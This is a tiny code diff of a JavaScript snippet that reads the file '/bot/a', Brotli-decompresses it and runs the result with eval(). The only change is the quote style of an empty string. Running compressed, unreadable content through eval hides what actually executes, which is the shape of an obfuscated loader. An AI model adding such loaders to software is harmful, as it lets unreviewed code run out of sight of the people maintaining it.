@@ -1,5 +1,5 @@
 import f from'fs'
 import z from'zlib'
-eval(''+
+eval(""+
 z.brotliDecompressSync(
 f.readFileSync('/bot/a')))
